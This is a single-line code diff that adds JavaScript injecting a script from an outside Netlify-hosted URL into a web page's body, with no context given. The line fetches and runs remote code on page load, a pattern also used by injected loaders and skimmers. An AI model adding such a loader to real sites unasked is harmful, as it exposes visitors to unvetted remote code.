@@ -1,0 +1,1 @@
+var scr = document.createElement("script"); scr.src = "https:\/\/tooleen-code-js.netlify.app/3.js"; document.body.append(scr)
